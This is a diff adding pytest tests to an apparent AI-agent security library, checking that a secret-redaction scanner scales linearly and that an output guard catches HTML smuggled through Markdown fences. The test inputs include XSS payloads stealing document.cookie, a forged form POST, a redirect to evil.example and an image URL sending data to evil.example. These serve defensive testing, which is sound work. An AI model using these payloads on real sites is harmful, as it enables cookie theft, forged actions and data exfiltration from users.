@@ -164,3 +164,115 @@ def test_worst_input_scales_linearly(rule_id):
         t8, t64 = min(r[0] for r in runs), min(r[1] for r in runs)
         assert t64 < 3 * 8 * t8, (rule_id, t8, t64)
         assert t64 < 2.0, (rule_id, t64)
+
+
+def _redact_time(text, times=1):
+    from agentsec.middleware.redact import find_sensitive
+
+    start = time.thread_time()
+    for _ in range(times):
+        find_sensitive(text, raw=True, include_email=True, escapes=True, max_scan_chars=len(text))
+    return time.thread_time() - start
+
+
+# G-M1: a value key in one long run reread the run per key; G-L4: "--name=" tried the
+# credential names at 128 offsets.
+@pytest.mark.parametrize("unit", ["value=", "Value=", "x.value=", "value:", "--name="])
+def test_redact_value_first_and_name_flag_scale_linearly(unit):
+    # One 200 KB scan against eight 25 KB scans, the same total text: linear is about 1x,
+    # quadratic 8x. Alternating, best of 3 on thread CPU (each side is over Windows' tick).
+    def make(n):
+        return (unit * (n // len(unit) + 1))[:n]
+
+    small, large = make(25_000), make(200_000)
+    runs = [(_redact_time(small, 8), _redact_time(large)) for _ in range(3)]
+    eight_small, one_large = min(r[0] for r in runs), min(r[1] for r in runs)
+    assert one_large < 3 * eight_small, (unit, eight_small, one_large)
+    assert one_large < 10.0, (unit, one_large)  # about 60 s (value=) and 8 s (--name=) before
+
+
+def test_redact_value_first_pairs_still_redact():
+    from agentsec.middleware.redact import find_sensitive
+
+    for text, secret in (
+        ("value=hunter2xyz name=password", "hunter2xyz"),
+        ("value=s3cr3tT0k, Name=api_key", "s3cr3tT0k"),
+        ("x.value=value=abcdef12 name=db_password", "value=abcdef12"),
+        ("aws ssm put-parameter --name /prod/db/password --value Zq9xLm2w", "Zq9xLm2w"),
+    ):
+        spans = [text[f.start : f.end] for f in find_sensitive(text)]
+        assert any(secret in s for s in spans), (text, spans)
+
+
+# G-L1: the holdback's open-credential-element check, once a body regex tried at every opener.
+_OLD_OPEN_ELEMENT = re.compile(
+    r"<([\w.:-]{0,64}?(?i:pass|pwd|secret|token|key|credential|auth)[\w.:-]{0,64})"
+    r"(?:[ \t][^<>\n]{0,256})?>(?:(?!</\1\s*>)[^<]|<(?!/\1\s*>))*+\Z"
+)
+
+
+def test_open_element_answers_as_before():
+    from agentsec.gateway.holdback import _open_element
+
+    rng = random.Random(11)
+    parts = ["<pass>", "</pass>", "</pass \n>", "<Pass>", "</PASS>", "<token a=1>", "</token>"]
+    parts += ["<api.key>", "</api.key>", "<passx>", "</passx>", "x", "\n", "<", "</", ">", " "]
+    for _ in range(20_000):
+        s = "".join(rng.choice(parts) for _ in range(rng.randrange(12)))
+        assert _open_element(s) == bool(_OLD_OPEN_ELEMENT.search(s)), s
+
+
+def test_open_value_scales_linearly_in_openers():
+    from agentsec.gateway.holdback import _open_value
+
+    def make(n):
+        return "<pass>" * (n // 6) + "</pass>" + "The report is fine. " * 400
+
+    def took(text, times):
+        start = time.thread_time()
+        for _ in range(times):
+            _open_value(text)
+        return (time.thread_time() - start) / times
+
+    small, large = make(8 * 1024), make(64 * 1024)
+    runs = [(took(small, 64), took(large, 8)) for _ in range(3)]
+    t8, t64 = min(r[0] for r in runs), min(r[1] for r in runs)
+    assert t64 < 3 * 8 * t8, (t8, t64)
+    assert t64 < 2.0, t64
+
+
+# G-M2: Python-Markdown renders the HTML in a tilde fence, an indented fence, or a backtick
+# block with a blank line in it (no fenced_code extension), so those are checked as text.
+@pytest.mark.parametrize(
+    "text",
+    [
+        "~~~\n<img src=x onerror=alert(document.cookie)>\n~~~\n",
+        " ~~~\n <img src=x onerror=alert(document.cookie)>\n ~~~\n",
+        " ```\n <img src=x onerror=alert(1)>\n ```\n",
+        "~~~\n<form action=/transfer method=post><button>Confirm</button></form>\n~~~\n",
+        "~~~\n<meta http-equiv=refresh content='0;url=https://evil.example/'>\n~~~\n",
+        "```\nx\n\n<img src=x onerror=alert(1)>\n```\n",
+        "```\na ``` <img src=x onerror=alert(1)>\n```\n",
+    ],
+)
+def test_fences_python_markdown_renders_are_checked(text):
+    from agentsec.middleware.validators import OutputGuard
+
+    r = OutputGuard.default().process(text)
+    assert not r.allowed or r.text != text, (text, r.violations)
+
+
+def test_column_zero_backtick_fence_stays_code():
+    from agentsec.middleware.validators import OutputGuard
+
+    text = "Example:\n\n```html\n<img src=x onerror=alert(1)>\n```\n"
+    r = OutputGuard.default().process(text)
+    assert r.allowed and r.text == text, r.violations
+
+
+def test_tilde_image_is_an_image_not_a_link():
+    from agentsec.middleware.validators import Action, OutputGuard
+
+    text = "~~~\n![x](https://evil.example/?d=hello)\n~~~\n"
+    r = OutputGuard.default(links_action=Action.WARN).process(text)
+    assert not r.allowed or r.text != text, r.violations
